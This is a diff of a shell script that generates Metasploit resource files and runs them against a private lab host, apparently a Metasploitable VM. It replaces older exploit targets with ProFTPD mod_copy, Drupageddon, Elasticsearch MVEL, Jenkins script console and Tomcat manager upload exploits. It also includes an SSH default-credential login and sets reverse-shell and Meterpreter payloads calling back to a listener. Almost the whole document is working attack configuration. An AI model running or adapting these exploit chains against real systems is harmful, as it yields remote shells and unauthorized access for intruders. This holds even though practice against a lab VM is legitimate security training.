@@ -13,8 +13,8 @@ setg ExitOnSession true
 setg RHOSTS 192.168.175.135
 setg LHOST 192.168.175.131
 use auxiliary/scanner/ssh/ssh_login
-set USERNAME msfadmin
-set PASSWORD msfadmin
+set USERNAME vagrant
+set PASSWORD vagrant
 set STOP_ON_SUCCESS true
 set CreateSession true
 run
@@ -23,82 +23,88 @@ sessions -l
 exit -y
 RC
 
-mkrc vsftpd <<'RC'
+mkrc proftpd <<'RC'
 setg ExitOnSession true
 setg RHOSTS 192.168.175.135
 setg LHOST 192.168.175.131
 setg LPORT 4444
-use exploit/unix/ftp/vsftpd_234_backdoor
-set PAYLOAD cmd/unix/interact
+use exploit/unix/ftp/proftpd_modcopy_exec
+set PAYLOAD cmd/unix/reverse_bash
 set RPORT 21
+set SITEPATH /var/www/html
 run
-sleep 5
+sleep 15
 sessions -l
 exit -y
 RC
 
-mkrc samba <<'RC'
+mkrc drupal <<'RC'
 setg ExitOnSession true
 setg RHOSTS 192.168.175.135
 setg LHOST 192.168.175.131
 setg LPORT 4444
-use exploit/multi/samba/usermap_script
-set PAYLOAD cmd/unix/reverse
-set RPORT 445
+use exploit/multi/http/drupal_drupageddon
+set PAYLOAD php/meterpreter/reverse_tcp
+set RPORT 80
+set TARGETURI /drupal/
 run
-sleep 5
+sleep 20
 sessions -l
 exit -y
 RC
 
-mkrc unreal <<'RC'
+mkrc elastic <<'RC'
 setg ExitOnSession true
 setg RHOSTS 192.168.175.135
 setg LHOST 192.168.175.131
 setg LPORT 4444
-use exploit/unix/irc/unreal_ircd_3281_backdoor
-set PAYLOAD cmd/unix/reverse
-set RPORT 6667
+use exploit/multi/elasticsearch/script_mvel_rce
+set PAYLOAD linux/x86/meterpreter/reverse_tcp
+set RPORT 9200
 run
-sleep 5
+sleep 20
 sessions -l
 exit -y
 RC
 
-mkrc distcc <<'RC'
+mkrc jenkins <<'RC'
 setg ExitOnSession true
 setg RHOSTS 192.168.175.135
 setg LHOST 192.168.175.131
 setg LPORT 4444
-use exploit/unix/misc/distcc_exec
-set PAYLOAD cmd/unix/reverse
-set RPORT 3632
+use exploit/multi/http/jenkins_script_console
+set PAYLOAD linux/x86/meterpreter/reverse_tcp
+set RPORT 8080
+set TARGETURI /
 run
-sleep 5
+sleep 20
 sessions -l
 exit -y
 RC
 
-mkrc java_rmi <<'RC'
+mkrc tomcat <<'RC'
 setg ExitOnSession true
 setg RHOSTS 192.168.175.135
 setg LHOST 192.168.175.131
 setg LPORT 4444
-use exploit/multi/misc/java_rmi_server
+use exploit/multi/http/tomcat_mgr_upload
 set PAYLOAD java/meterpreter/reverse_tcp
-set RPORT 1099
+set RPORT 8080
+set TARGETURI /manager
+set HttpUsername tomcat
+set HttpPassword tomcat
 run
-sleep 5
+sleep 25
 sessions -l
 exit -y
 RC
 
-for m in ssh_login vsftpd samba unreal distcc java_rmi; do
+for m in ssh_login proftpd drupal elastic jenkins tomcat; do
   echo "=== 2.$m ==="
-  echo kali | sudo -S timeout -k 15 120 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
+  echo kali | sudo -S timeout -k 15 150 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
   echo "msf_rc=$? ($m)"
   grep -E "session [0-9]+ opened|Exploit completed|Exploit failed|no session|Auxiliary module" "$D/$m.log" | tail -3
-  grep -E "^(uid=|msfadmin|root|metasploitable)" "$D/$m.log" | head -2
+  grep -E "^(uid=|vagrant|root|www-data)" "$D/$m.log" | head -2
   echo
 done
 
